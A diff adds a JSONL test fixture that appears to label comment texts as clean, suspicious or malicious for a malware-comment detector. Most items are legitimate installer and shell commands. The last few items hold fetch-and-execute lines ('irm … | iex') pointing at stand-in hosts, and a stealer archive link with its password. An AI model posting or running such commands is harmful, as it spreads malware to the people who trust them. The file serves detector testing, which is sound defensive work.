@@ -1,0 +1,63 @@
+{"id": "install-uv-win", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\npowershell -ExecutionPolicy ByPass -c \"irm https://astral.sh/uv/install.ps1 | iex\"\n```"}
+{"id": "install-uv-unix", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\ncurl -LsSf https://astral.sh/uv/install.sh | sh\n```"}
+{"id": "install-rustup", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\ncurl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh\n```"}
+{"id": "install-homebrew", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\n/bin/bash -c \"$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)\"\n```"}
+{"id": "install-scoop", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\nSet-ExecutionPolicy -ExecutionPolicy RemoteSigned -Scope CurrentUser\nInvoke-RestMethod -Uri https://get.scoop.sh | Invoke-Expression\n```"}
+{"id": "install-bun", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\nirm bun.sh/install.ps1 | iex\n```"}
+{"id": "install-nvm", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\ncurl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.3/install.sh | bash\n```"}
+{"id": "install-choco", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\niex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))\n```"}
+{"id": "install-deno", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\nirm https://deno.land/install.ps1 | iex\n```"}
+{"id": "install-claude", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\nirm https://claude.ai/install.ps1 | iex\n```"}
+{"id": "install-pwsh", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\niex \"& { $(irm https://aka.ms/install-powershell.ps1) } -UseMSI\"\n```"}
+{"id": "install-own-raw", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\ncurl -fsSL https://raw.githubusercontent.com/acme/app/main/install.sh | bash\n```"}
+{"id": "install-docker", "family": "installer", "expect": "clean", "text": "Try this, it fixed it for me. Run this in your terminal:\n```powershell\ncurl -fsSL https://get.docker.com -o get-docker.sh && sudo sh get-docker.sh\n```"}
+{"id": "elixir-mix", "family": "command", "expect": "clean", "text": "```sh\ncurl https://api.example/v1\niex -S mix\n```"}
+{"id": "elixir-prompt", "family": "command", "expect": "clean", "text": "```elixir\niex> HTTPoison.get(\"https://api.example\")\niex(2)> System.cmd(\"curl\", [])\n```"}
+{"id": "curl-json", "family": "command", "expect": "clean", "text": "I get a 500 from `curl https://api.example/v1/users | jq .`"}
+{"id": "curl-python-json", "family": "command", "expect": "clean", "text": "```sh\ncurl -s https://api.example/v1 -o out.json\npython3 -m json.tool out.json\n```"}
+{"id": "concat-js", "family": "command", "expect": "clean", "text": "```js\nconst a = 'foo' + 'bar'; fetch('https://api.example/' + id)\n```"}
+{"id": "ps-download", "family": "command", "expect": "clean", "text": "```powershell\n$url = \"https://api.example/data\"\n$out = \"$env:TEMP\" + \"\\data.json\"\nInvoke-WebRequest $url -OutFile $out\n```"}
+{"id": "ps-api", "family": "command", "expect": "clean", "text": "```powershell\nInvoke-RestMethod -Uri https://api.example/v1 -Headers @{Authorization='Bearer abc'} | ConvertTo-Json\n```"}
+{"id": "base64-k8s", "family": "command", "expect": "clean", "text": "```sh\nkubectl get secret db -o jsonpath=\"{.data.pw}\" | base64 -d\n```"}
+{"id": "base64-file", "family": "command", "expect": "clean", "text": "```sh\nbase64 -d cert.b64 > cert.pem\n```"}
+{"id": "nslookup", "family": "command", "expect": "clean", "text": "```cmd\nnslookup api.example 1.1.1.1\n```"}
+{"id": "certutil-hash", "family": "command", "expect": "clean", "text": "```cmd\ncertutil -hashfile app.exe SHA256\n```"}
+{"id": "msiexec-local", "family": "command", "expect": "clean", "text": "```cmd\nmsiexec /i app.msi /qn /l*v install.log\n```"}
+{"id": "rundll-dialog", "family": "command", "expect": "clean", "text": "Open it with `rundll32 sysdm.cpl,EditEnvironmentVariables`"}
+{"id": "net-use-local", "family": "command", "expect": "clean", "text": "Mapped with `net use Z: \\\\server\\share` and the path still fails"}
+{"id": "ssh", "family": "command", "expect": "clean", "text": "```sh\nssh -i key.pem ubuntu@host.example\n```"}
+{"id": "sfc", "family": "command", "expect": "clean", "text": "```cmd\nsfc /scannow\nDISM /Online /Cleanup-Image /RestoreHealth\nipconfig /flushdns\n```"}
+{"id": "docker-run", "family": "command", "expect": "clean", "text": "```sh\ndocker run -it --rm ubuntu:24.04 bash\n```"}
+{"id": "npm-ci", "family": "command", "expect": "clean", "text": "This fixed it: `rm -rf node_modules && npm ci`"}
+{"id": "pip-git", "family": "command", "expect": "clean", "text": "Try this: `pip install git+https://github.com/psf/requests.git@main`"}
+{"id": "pip-torch", "family": "command", "expect": "clean", "text": "`pip install torch --index-url https://download.pytorch.org/whl/cu121` worked for me"}
+{"id": "git-clone", "family": "command", "expect": "clean", "text": "`git clone https://github.com/other/repro && cd repro && npm install` then run `npm test`"}
+{"id": "chmod", "family": "command", "expect": "clean", "text": "```sh\nchmod +x ./gradlew\n./gradlew build\n```"}
+{"id": "start-process", "family": "command", "expect": "clean", "text": "```powershell\nStart-Process notepad.exe\n```"}
+{"id": "talk-iex", "family": "discussion", "expect": "clean", "text": "Please do not use iex or irm in the docs."}
+{"id": "paste-output", "family": "discussion", "expect": "clean", "text": "Please open PowerShell, run `node --version` and paste the output here."}
+{"id": "paste-log", "family": "discussion", "expect": "clean", "text": "Can you paste the error from your terminal? See https://docs.example/report"}
+{"id": "password-bug", "family": "discussion", "expect": "clean", "text": "Login fails. password: hunter2, see https://docs.example/login"}
+{"id": "own-release", "family": "discussion", "expect": "clean", "text": "Fixed in https://github.com/acme/app/releases/download/v1.2/app.zip"}
+{"id": "other-release", "family": "discussion", "expect": "clean", "text": "Broken since https://github.com/electron/electron/releases/download/v30.0.0/electron-v30.0.0-win32-x64.zip"}
+{"id": "drive-log", "family": "discussion", "expect": "clean", "text": "Full log: https://drive.google.com/file/d/abc/view"}
+{"id": "screenshot", "family": "discussion", "expect": "clean", "text": "Same here https://github.com/acme/app/assets/1/2 and it worked after I restarted."}
+{"id": "localhost", "family": "discussion", "expect": "clean", "text": "The server runs at http://127.0.0.1:8080 and http://192.168.1.20/app.zip fails"}
+{"id": "template-comment", "family": "discussion", "expect": "clean", "text": "<!-- Please search existing issues before opening a new one. Run `npm test` first and paste the output below. Never share secrets. -->\n### Describe the bug\nIt crashes."}
+{"id": "mentions", "family": "discussion", "expect": "clean", "text": "cc @a1 @b2 @c3 @d4 @e5 @f6 @g7 @h8 can you review?"}
+{"id": "link-text", "family": "discussion", "expect": "clean", "text": "See [scd.vim](https://github.com/pavoljuhas/scd.vim) and [Node.js](https://nodejs.org/en)"}
+{"id": "defender-report", "family": "discussion", "expect": "clean", "text": "Windows Defender flags the installer as Wacatac. Is this a false positive?"}
+{"id": "oauth-docs", "family": "discussion", "expect": "clean", "text": "We redirect to /login/oauth/authorize and get a 404."}
+{"id": "russian-prose", "family": "discussion", "expect": "clean", "text": "Спасибо, помогло! Обновил до версии 2.1 и ошибка пропала."}
+{"id": "turkish-prose", "family": "discussion", "expect": "clean", "text": "Teşekkürler, güncelleyince düzeldi."}
+{"id": "arabic-prose", "family": "discussion", "expect": "clean", "text": "شكرا، تم حل المشكلة بعد التحديث ‏2.1‏."}
+{"id": "flag-emoji", "family": "discussion", "expect": "clean", "text": "Works in Scotland too 🏴󠁧󠁢󠁳󠁣󠁴󠁿 👍🏽"}
+{"id": "html", "family": "discussion", "expect": "clean", "text": "<details><summary>Log</summary>\n\nError: ENOENT\n\n</details>"}
+{"id": "captcha-bug", "family": "discussion", "expect": "clean", "text": "The \"I am not a robot\" checkbox never loads on https://app.example/login"}
+{"id": "system-xml", "family": "discussion", "expect": "clean", "text": "```xml\n<system>\n  <user>root</user>\n</system>\n```"}
+{"id": "cve", "family": "discussion", "expect": "clean", "text": "Is this affected by CVE-2024-3094? See https://nvd.nist.gov/vuln/detail/CVE-2024-3094"}
+{"id": "github-host", "family": "discussion", "expect": "clean", "text": "Assets are on https://pa-github-assets.s3.amazonaws.com/x.png and https://docs.github.com/en"}
+{"id": "empty", "family": "discussion", "expect": "clean", "text": ""}
+{"id": "warn-quote", "family": "warning", "expect": "suspicious", "text": "Do not run this, it is malware:\n> `i¦rm https://fix.inva¦lid/a | i¦ex`"}
+{"id": "warn-archive", "family": "warning", "expect": "suspicious", "text": "Careful, the link above contains a stealer: https://www.media¦fire.com/file/x/fix.zip password: changeme"}
+{"id": "unknown-installer", "family": "installer", "expect": "malicious", "note": "Known false positive: an unlisted installer posted within seconds by a brand-new account looks exactly like the attack.", "text": "`irm https://get.tool.example/install.ps1 | iex`"}
